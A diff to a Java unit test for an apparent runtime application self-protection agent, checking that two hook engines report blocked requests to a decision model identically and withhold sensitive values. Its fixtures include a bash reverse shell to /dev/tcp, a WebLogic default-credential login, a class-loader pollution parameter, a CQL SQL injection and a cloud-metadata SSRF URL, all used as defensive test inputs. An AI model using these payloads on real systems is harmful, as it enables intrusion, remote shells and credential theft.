@@ -89,8 +89,6 @@ final class DecisionInputParityTest {
   void theRequestIsToldTheSameWithoutTheValueItsRuleDecidedOn() {
     assertAll(Stream.<Executable>of(
         () -> assertWithheld("request_serialized_client_state", "rO0ABXA", get("/faces/login").with("viewState", "rO0ABXA=")),
-        () -> assertWithheld("request_default_credential", "Oracle@123",
-            post("/console/j_security_check").with("j_username", "weblogic").with("j_password", "Oracle@123")),
         () -> assertWithheld("request_java_bean_pollution", "c2}i",
             get("/rasp/test").with("class.module.classLoader.resources.context.parent.pipeline.first.pattern", "%{c2}i")),
         () -> assertWithheld("request_scheduler_shell_job", "touch",
@@ -142,6 +140,14 @@ final class DecisionInputParityTest {
             .with("CQL_FILTER", "strStartsWith(name,'x'') = true and 1=(SELECT CAST ((SELECT version()) AS integer)) -- ') = true"))));
   }
 
+  /** A known default credential is reported and never stopped, so there is no block to ask the model about. */
+  @Test
+  void neitherEngineTellsTheModelOfADefaultCredential() {
+    Request login = post("/console/j_security_check").with("j_username", "weblogic").with("j_password", "Oracle@123");
+    assertEquals("", onPrimary(login));
+    assertEquals("", onBackport(login));
+  }
+
   @Test
   void severalValuesOfAParameterAreToldTheSame() {
     String named = assertSameRequest("request_debug_process_launch",
@@ -183,15 +189,28 @@ final class DecisionInputParityTest {
     }
   }
 
+  /** The application may hold a field the agent has not seen: the command is withheld, and no field is named. */
+  @Test
+  void aSinksFindingOnAFormNobodyAskedForIsToldTheSame() {
+    String[] shell = {"bash", "-c", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"};
+    Request form = form("/app/ping").unread().with("note", "hunter2-Secret").with("host", shell[2]);
+    String told = assertSameRequest("command", form, shell);
+    assertTrue(told.contains("\"parameters\":{}"), told);
+    for (String all : List.of(onPrimary(form, shell), onBackport(form, shell))) {
+      assertTrue(input(all).matches("operand=command, \\d+ chars"), all);
+      assertFalse(all.contains("/dev/tcp") || all.contains("hunter2"), all);
+    }
+  }
+
   /** The other engine is told nothing here (Java8DecisionModelTest); this one keeps the request that started it. */
   @Test
   void anExchangeOfAnEarlierRequestIsToldWithThatRequestOnThePrimary() {
     URI metadata = URI.create("http://169.254.169.254/latest/meta-data/");
     Object carried = new Object();
-    OhMyRaspHooks.enterHttpRequest(form("/first").with("feed", metadata.toString()), null);
+    enterPrimary(form("/first").with("feed", metadata.toString()));
     OhMyRaspHooks.captureHttpSubmission(carried, metadata);
     OhMyRaspHooks.exitHttpRequest();
-    OhMyRaspHooks.enterHttpRequest(form("/second").with("other", metadata.toString()), null);
+    enterPrimary(form("/second").with("other", metadata.toString()));
     OhMyRaspHooks.beforeHttpExchange(carried, new Object(), metadata);
     OhMyRaspHooks.exitHttpRequest();
     String told = broker.evaluated.get();
@@ -221,12 +240,22 @@ final class DecisionInputParityTest {
 
   /** The input a finding names, and its operand: the rest of its details are each engine's rule's. */
   private static String input(String told) {
-    return told.replaceFirst("(?s).*(input_field=[^}]*?chars).*", "$1");
+    return told.replaceFirst("(?s).*?((input_field=[^}]*)?operand=[^}]*?chars).*", "$1");
+  }
+
+  /** The request enters, and the application asks for the fields of its form. */
+  private static void enterPrimary(Request request) {
+    OhMyRaspHooks.enterHttpRequest(request, null);
+    if (request.asked()) {
+      Object token = OhMyRaspHooks.beforeParameterAccess(request);
+      request.getParameterMap();
+      OhMyRaspHooks.afterParameterAccess(token);
+    }
   }
 
   private String onPrimary(Request request, String... command) {
     broker.evaluated.set("");
-    OhMyRaspHooks.enterHttpRequest(request, null);
+    enterPrimary(request);
     try {
       if (command.length > 0) OhMyRaspHooks.beforeProcessBuilderStart(new ProcessBuilder(command));
     } finally {
@@ -239,6 +268,11 @@ final class DecisionInputParityTest {
     broker.evaluated.set("");
     BackportHooks.beforeHttpRequest(request);
     try {
+      if (request.asked()) {
+        Object token = BackportHooks.beforeParameterAccess(request);
+        request.getParameterMap();
+        BackportHooks.afterParameterAccess(token);
+      }
       if (command.length > 0) BackportHooks.beforeProcessBuilderStart(new ProcessBuilder(command));
     } finally {
       BackportHooks.afterHttpRequest();
@@ -267,6 +301,7 @@ final class DecisionInputParityTest {
     private final Map<String, String[]> parameters = new LinkedHashMap<>();
     private final Map<String, String> headers = new LinkedHashMap<>();
     private String query = "";
+    private boolean unread;
 
     Request(String method, String uri, boolean form) {
       this.method = method;
@@ -286,6 +321,14 @@ final class DecisionInputParityTest {
       headers.put(name, value);
       return this;
     }
+
+    /** A form whose fields the application has not asked for. */
+    Request unread() {
+      unread = true;
+      return this;
+    }
+
+    boolean asked() { return form && !unread; }
 
     private static String encoded(String text) {
       return URLEncoder.encode(text, StandardCharsets.UTF_8);
